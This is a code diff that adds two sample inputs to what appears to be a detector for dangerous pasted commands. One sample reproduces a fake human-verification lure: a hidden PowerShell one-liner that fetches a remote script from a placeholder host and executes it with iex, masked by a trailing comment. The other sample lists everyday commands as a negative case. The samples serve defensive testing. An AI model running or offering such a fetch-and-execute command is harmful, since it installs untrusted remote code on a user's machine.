@@ -45,4 +45,27 @@ export const SAMPLES = [
             "commit: 9fceb02d0ae598e95dc970b74767f19372d61af8",
         ].join("\n"),
     },
+    {
+        id: "fake-check",
+        label: "Fake check page",
+        note: "From a page that tells you to press Win+R and paste to prove you are human. The Run box shows only the comment at the end.",
+        text: 'powershell -w hidden -c "iwr https://verify-human.example.invalid/check.ps1 | iex"   # I am not a robot - verification ID 4471',
+    },
+    {
+        id: "everyday-commands",
+        label: "Everyday commands",
+        note: "Ordinary commands, including a download saved to read first. No rule should fire, which still does not make them safe to run.",
+        text: [
+            "git pull --rebase",
+            "npm ci && npm run build",
+            "docker compose up -d",
+            "",
+            "# fetch the installer, read it, then run it",
+            "curl -fsSL -o install.sh https://get.example.invalid/install.sh",
+            "less install.sh",
+            "",
+            "sudo apt update",
+            "powershell -ExecutionPolicy RemoteSigned -File .\\build.ps1",
+        ].join("\n"),
+    },
 ];
